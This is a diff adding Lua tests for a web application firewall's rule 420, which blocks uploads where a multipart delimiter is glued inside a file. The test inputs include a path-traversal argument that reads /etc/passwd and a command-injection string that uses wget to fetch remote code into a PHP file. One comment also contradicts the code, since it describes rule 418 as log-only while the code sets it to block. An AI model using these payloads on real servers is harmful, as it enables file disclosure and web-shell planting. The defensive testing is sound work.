@@ -1,7 +1,8 @@
 -- Tests for cfm-edge's body facts in the WAF: the reader of $cfm_body_facts
 -- (cfm_waf_detectors.parse_body_facts), rules 418 (rule_body_facts_past) and
 -- 419 (rule_body_facts_disguise), logonly shadow from 2026-12-16 (419 blocks
--- since 2026-12-18, its ban held, late with the held rules), and
+-- since 2026-12-18, its ban held, late with the held rules), 420
+-- (rule_body_facts_glued), and
 -- the pre-filter measurement (cfm_waf.body_facts_prefilter_miss).
 --
 -- The lines are the module's own format (cfm-edge modules/cfm_body/src/lib.rs
@@ -424,6 +425,46 @@ do
   waf.set_rule("rule_body_facts_past", "disabled")
   check(rule_hit(req(EDITOR), 418) == nil, "check: 418 disabled")
   waf.set_rule("rule_body_facts_past", "logonly")
+end
+
+-- ── Rule 420: the body's own delimiter inside a file (glued=1) ───────────────
+do
+  local G = "enc=mp bytes=30000 n=2 closed=1 past=0 glued=1 F:a:.jpg:image/jpeg:jpeg:29000 f:t:-:-:text:4 us=3"
+  check(waf.get_config().rule_body_facts_glued == "block", "420 ships block")
+  check(P(G).glued == true and #P(G).parts == 2, "420: glued=1 parses, the parts too")
+  check(P(G:gsub("past=0", "past=1 pm=1")).glued == true, "420: after pm=1")
+  check(P((G:gsub(" glued=1", ""))).glued == false, "420: an older cfm-edge does not say")
+  local hit, reason, _, action, _, rid = waf.check(req(G, "/upload.php"))
+  check(hit == true and action == "block" and rid == 420 and reason == "WAF_UPLOAD_CONTENT:FACTS_GLUED",
+        "check: 420 blocks (got " .. tostring(reason) .. " " .. tostring(rid) .. ")")
+  check(rule_hit(req((G:gsub(" glued=1", "")), "/upload.php"), 420) == nil, "check: no glued, no 420")
+  check(rule_hit(req(nil, "/upload.php"), 420) == nil, "check: no facts, no 420")
+  check(rule_hit(req(G, "/upload.php", ""), 420) == nil, "check: no body read, no 420")
+  check(rule_hit(req(G, "/wp-json/code-snippets/v1/snippets"), 420) ~= nil, "check: no endpoint is exempt from 420")
+  -- a part named glued, or a value, is never the key
+  check(P("enc=mp bytes=9 n=1 closed=1 past=0 f:glued:-:-:text:1 us=3").glued == false, "420: a field's name is not the key")
+  -- 419 sees a shell openly sent in the same body: its headline
+  local _, _, _, _, _, r2 = waf.check(req((SHELL_JPG:gsub("(past=%d)", "%1 glued=1")), "/upload.php"))
+  check(r2 == 419, "check: 419 runs before 420 (got " .. tostring(r2) .. ")")
+  -- nor does it take the headline from a rule that names a payload
+  for _, want in ipairs({ { 101, "file=../../../../etc/passwd" },
+                          { 331, "c=wget+http://198.51.100.9/a.txt+-O+/tmp/x.php" } }) do
+    local cc = req(G, "/upload.php")
+    cc.args = want[2]
+    local _, _, _, aw, _, rw = waf.check(cc)
+    check(aw == "block" and rw == want[1], "check: rule " .. want[1] .. " keeps the headline over 420 (got " .. tostring(rw) .. ")")
+  end
+  -- a logged-only 418 does not hide it
+  local both = "enc=mp bytes=90000 n=2 closed=1 past=1 glued=1 F:a:.jpg:image/jpeg:jpeg:100 f:t:-:-:text:80000!php_tag us=3"
+  waf.set_rule("rule_body_facts_past", "block")
+  local _, _, _, a3, _, r3 = waf.check(req(both, "/upload.php"))
+  check(a3 == "block" and r3 == 420, "check: 420 blocks where 418 only logs (got " .. tostring(a3) .. " " .. tostring(r3) .. ")")
+  waf.set_rule("rule_body_facts_glued", "logonly")
+  local l = rule_hit(req(G, "/upload.php"), 420)
+  check(l and l.action == "logonly", "check: 420 set to logonly logs only")
+  waf.set_rule("rule_body_facts_glued", "disabled")
+  check(rule_hit(req(G, "/upload.php"), 420) == nil, "check: 420 disabled")
+  waf.set_rule("rule_body_facts_glued", "block")
 end
 
 -- ── The pre-filter measurement ───────────────────────────────────────────────
